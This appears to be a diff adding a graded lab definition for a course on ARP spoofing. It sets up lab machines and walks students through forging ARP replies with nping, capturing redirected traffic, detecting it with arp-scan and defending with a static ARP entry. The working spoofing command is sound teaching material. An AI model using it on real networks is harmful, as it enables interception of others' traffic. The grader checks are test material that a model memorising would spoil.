@@ -1,0 +1,216 @@
+title: "On-path attack: ARP spoofing"
+course: Security
+level: Advanced
+minutes: 40
+summary: Use forged ARP replies to redirect a victim's traffic through an attacker machine, read what passes through, and defend with arp-scan and a static ARP entry.
+vars:
+  s: { min: 10, max: 99 }
+  n: { min: 100, max: 199 }
+  flag: { token: 8 }
+  r1: { token: 2 }
+  r2: { token: 2 }
+  r3: { token: 2 }
+  a1: { token: 2 }
+  a2: { token: 2 }
+  a3: { token: 2 }
+machines:
+  victim:
+    network: lan
+    ip: 10.0.1.{{n}}/24
+    gateway: 10.0.1.1
+    setup: |
+      # A record of every change to the ARP table, for the checks and for the student to read
+      setsid ip monitor neigh > /var/log/arp-changes.log 2>&1 </dev/null &
+  attacker:
+    network: lan
+    ip: 10.0.1.50/24
+    gateway: 10.0.1.1
+    setup: |
+      ip link set eth0 address 02:00:5e:{{a1}}:{{a2}}:{{a3}}
+  router:
+    networks: { lan: 10.0.1.1/24, wan: 10.0.2.1/24 }
+    forward: true
+    setup: |
+      ip link set eth0 address 02:00:5e:{{r1}}:{{r2}}:{{r3}}
+  server:
+    network: wan
+    ip: 10.0.2.{{s}}/24
+    gateway: 10.0.2.1
+    setup: |
+      mkdir -p /srv/www
+      echo "secret-{{flag}}" > /srv/www/index.html
+      httpd -p 80 -h /srv/www
+hubs: [lan]
+intro: |
+  **victim**, **attacker** and **router** share one network, **lan**, that works like an old
+  **hub**: every frame sent by one machine is delivered to every other machine on it. **router**
+  also reaches **server** on a second network, **wan**. victim's traffic to the server normally
+  goes straight through the router.
+
+  Earlier labs showed that a machine learns MAC addresses with **ARP**, and trusts every answer it
+  hears, with no check that the answer is true. **ARP spoofing** abuses that trust: the attacker
+  sends ARP replies that are lies, claiming to own an address it does not own. A victim that
+  believes the lie sends its traffic to the attacker instead of the real owner. This is an
+  **on-path attack** (also called a man-in-the-middle attack): the attacker sits between the
+  victim and where its traffic should go, and can read or change it.
+
+  **Warning:** Attack only your own lab machines, as in this lab. Spoofing ARP on a network you do
+  not own or have written permission to test is illegal, and on a real network it can break other
+  people's connections.
+
+  **Before you start:**
+
+  - You are signed in as `student` on every machine and can use `sudo` without a password.
+  - Each machine has a tab and two terminals, **Terminal 1** and **Terminal 2**.
+  - To save text in a file, use `echo TEXT > FILE` or the **File editor** button.
+  - A word in CAPITALS in an example is a placeholder: replace it with your own value.
+  - `ip neigh` shows the table of MAC addresses a machine has learned (the **ARP table**).
+tasks:
+  - title: Normal traffic
+    text: |
+      Check that **victim** can reach **server** normally, and see which MAC address it uses to
+      get there.
+
+      1. On **victim**, run `curl -s -m 8 http://10.0.2.{{s}}/`. It should print `secret-{{flag}}`.
+      2. Run `ip neigh show 10.0.1.1`. This is the router's MAC address on the lan, the one victim
+         uses for every address outside its own network (see the ARP lab for why).
+
+      **Save your answer:** that MAC address, in the file `~/router-mac.txt` on **victim**.
+    hint: "`ip neigh show 10.0.1.1` prints a line ending `lladdr MAC REACHABLE` (or a similar state). Copy the address after `lladdr` into `router-mac.txt` with `echo MAC > router-mac.txt`."
+    check:
+      on: victim
+      run: |
+        f=/home/student/router-mac.txt
+        [ -s "$f" ] || { echo "router-mac.txt is missing or empty on victim."; exit 1; }
+        got=$(tr 'A-F-' 'a-f:' < "$f" | tr -d ' \t\r\n')
+        [ "$got" = "02:00:5e:{{r1}}:{{r2}}:{{r3}}" ] || { echo "That is not the router's MAC address yet."; exit 1; }
+  - title: Forge ARP replies
+    text: |
+      Be the attacker. On **attacker**, send forged ARP replies to **victim**, claiming that
+      `10.0.1.1` (the router) is at the attacker's own MAC address. Use `nping`, a tool for
+      crafting custom packets:
+
+      ```
+      ME=$(cat /sys/class/net/eth0/address)
+      ping -c1 -W2 10.0.1.{{n}} >/dev/null
+      VICTIM=$(ip neigh show 10.0.1.{{n}} | awk '{print $5}')
+      sudo nping --arp --arp-type ARP-reply \
+        --arp-sender-mac $ME --arp-sender-ip 10.0.1.1 \
+        --arp-target-mac $VICTIM --arp-target-ip 10.0.1.{{n}} \
+        --dest-mac $VICTIM \
+        -c 30 --delay 500ms 10.0.1.{{n}}
+      ```
+
+      - `--arp-type ARP-reply` sends a reply, not a request: a lying ARP reply works even when
+        nobody asked, because machines update their table from any reply they see.
+      - `--arp-sender-mac` and `--arp-sender-ip` are the lie: "the owner of `10.0.1.1` has this MAC".
+      - `--arp-target-mac`, `--arp-target-ip` and `--dest-mac` address the reply to the victim. The
+        first two lines of the commands find the victim's MAC: `ping` makes attacker learn it, and
+        `ip neigh` shows it.
+      - `-c 30 --delay 500ms` repeats it for about 15 seconds, so the lie keeps winning over the
+        router's own, true replies.
+
+      Run that command, then, on **victim**, check `ip neigh show 10.0.1.1` again. It should now
+      show the attacker's MAC address instead of the router's.
+    hint: "Run the command as shown. If victim's table does not change, run it again: ARP entries expire and get relearned, so timing matters."
+    points: 2
+    check:
+      on: victim
+      run: |
+        grep -a "^10.0.1.1 " /var/log/arp-changes.log | grep -qi "lladdr 02:00:5e:{{a1}}:{{a2}}:{{a3}}" || { echo "victim does not believe the attacker is the router yet. Send the forged ARP replies from attacker."; exit 1; }
+  - title: See the redirected traffic
+    text: |
+      With victim's table poisoned, its traffic to anything outside the lan is sent to **attacker**,
+      not the router. Watch it arrive.
+
+      On **attacker**, run:
+
+      ```
+      sudo tcpdump -n -i eth0 host 10.0.1.{{n}} and not arp
+      ```
+
+      Leave it running, and on **victim**, in the other terminal, run:
+
+      ```
+      curl -s -m 5 http://10.0.2.{{s}}/
+      ```
+
+      (It will likely fail or hang, because the attacker does not forward the traffic on; that is
+      expected.) On **attacker**, you should see victim's packets to `10.0.2.{{s}}` go by. Stop
+      `tcpdump` with `Ctrl+C`.
+
+      **Save your answer:** on **attacker**, write the destination IP address you captured
+      (`10.0.2.{{s}}`) into `~/captured-dest.txt`.
+    hint: "If nothing appears, re-run the forged ARP replies (the entry can expire in a few seconds), then re-run the curl on victim while tcpdump is already running."
+    points: 2
+    check:
+      on: attacker
+      run: |
+        f=/home/student/captured-dest.txt
+        [ -s "$f" ] || { echo "captured-dest.txt is missing or empty on attacker."; exit 1; }
+        [ "$(tr -d ' \t\r\n' < "$f")" = "10.0.2.{{s}}" ] || { echo "That is not the destination address you should have captured."; exit 1; }
+  - title: Detect the attack
+    text: |
+      Be the defender on **victim**. **arp-scan** actively asks every address on the local network
+      who has it, and lists every answer, so two machines claiming the same address both show up.
+
+      Run:
+
+      ```
+      sudo arp-scan -q -l -I eth0
+      ```
+
+      - `-l` scans the whole local network.
+      - `-q` shortens the output (quiet).
+
+      While the attack from the last task is still running (re-run the `nping` command on
+      **attacker** if it has stopped), look for `10.0.1.1` in the list. It should appear **twice**,
+      with two different MAC addresses: the real router and the attacker.
+
+      **Save your answer:** run the scan again with its output saved, while the attack runs:
+
+      ```
+      sudo arp-scan -q -l -I eth0 > scan.txt
+      ```
+
+      Then the file `~/scan.txt` on **victim** must show `10.0.1.1` twice.
+    questions:
+      - ask: Besides seeing an address claimed twice with arp-scan, name one other sign that a machine's ARP table was tampered with.
+        lines: 3
+      - ask: Why does ARP have no way to check whether a reply is true?
+        lines: 3
+    hint: "If `10.0.1.1` only appears once, the attack has stopped; start it again on attacker and run arp-scan again right after."
+    check:
+      on: victim
+      run: |
+        f=/home/student/scan.txt
+        [ -s "$f" ] || { echo "scan.txt is missing or empty on victim."; exit 1; }
+        grep -c "^10\.0\.1\.1\b" "$f" | grep -qv "^[01]$" || { echo "scan.txt does not show 10.0.1.1 twice. Run the forged ARP replies on attacker while you scan."; exit 1; }
+        grep -qi "02:00:5e:{{a1}}:{{a2}}:{{a3}}" "$f" || { echo "The attacker's MAC is not in scan.txt."; exit 1; }
+  - title: Defend with a static entry
+    text: |
+      Fix **victim** so that no forged reply can change its idea of the router's address again.
+
+      On **victim**, add a **permanent** ARP entry for `10.0.1.1`, using the real router's MAC
+      address from `router-mac.txt`:
+
+      ```
+      sudo ip neigh replace 10.0.1.1 lladdr MAC dev eth0 nud permanent
+      ```
+
+      `nud permanent` means the entry is never removed or overwritten by anything victim hears on
+      the network, so a forged reply has no effect. (A user with `sudo` on victim could still
+      change it, which is why this only defends against the network, not a compromised machine.)
+
+      Then, on **attacker**, send the forged replies again (reuse the command from the earlier
+      task). victim must still show the router's true MAC, and must still be able to reach the
+      server.
+    hint: "`sudo ip neigh replace 10.0.1.1 lladdr MAC dev eth0 nud permanent`, using the MAC from `router-mac.txt`. Check with `ip neigh show 10.0.1.1`: it should end with `PERMANENT`."
+    points: 2
+    check:
+      on: victim
+      run: |
+        e=$(ip neigh show 10.0.1.1 dev eth0)
+        grep -qi permanent <<<"$e" || { echo "There is no permanent ARP entry for 10.0.1.1 on victim yet."; exit 1; }
+        grep -qi "lladdr 02:00:5e:{{r1}}:{{r2}}:{{r3}}" <<<"$e" || { echo "The permanent entry does not have the router's real MAC address."; exit 1; }
+        curl -s -m 8 http://10.0.2.{{s}}/ | grep -q "secret-{{flag}}" || { echo "victim can no longer reach the server."; exit 1; }
